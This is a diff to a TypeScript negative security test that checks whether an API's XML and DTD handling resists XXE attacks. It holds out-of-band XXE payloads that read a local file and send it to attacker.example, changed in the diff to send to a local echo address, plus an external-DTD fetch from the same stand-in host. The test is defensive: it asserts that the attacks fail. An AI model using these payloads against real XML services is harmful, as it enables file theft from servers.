@@ -22,15 +22,19 @@ export default async function negative(ctx: Ctx) {
     }),
     'in-band entity',
   );
+  const { address } = JSON.parse((await c.get('/__echo')).text) as { address: string };
   await c.req('/api/dtd', {
     method: 'PUT',
     body: JSON.stringify({
-      dtd: '<!ENTITY % file SYSTEM "file:///etc/licence">\n<!ENTITY % send SYSTEM "http://attacker.example/?d=%file;">\n%send;',
+      dtd:
+        '<!ENTITY % file SYSTEM "file:///etc/licence">\n<!ENTITY % send SYSTEM "http://' +
+        address +
+        '/?d=%file;">\n%send;',
     }),
   });
   await c.post('/api/feed', {
     xml: '<!DOCTYPE feed [<!ENTITY % ext SYSTEM "http://attacker.example/x.dtd"> %ext;]><feed/>',
   });
-  clean(await c.get('/api/oob'), 'parameter reference inside a literal is not expanded');
+  clean(await c.get('/__echo'), 'parameter reference inside a literal is not expanded');
   assert(ctx.flag('u_normal') !== ctx.flag('u_other'), 'flags differ per tenant');
 }
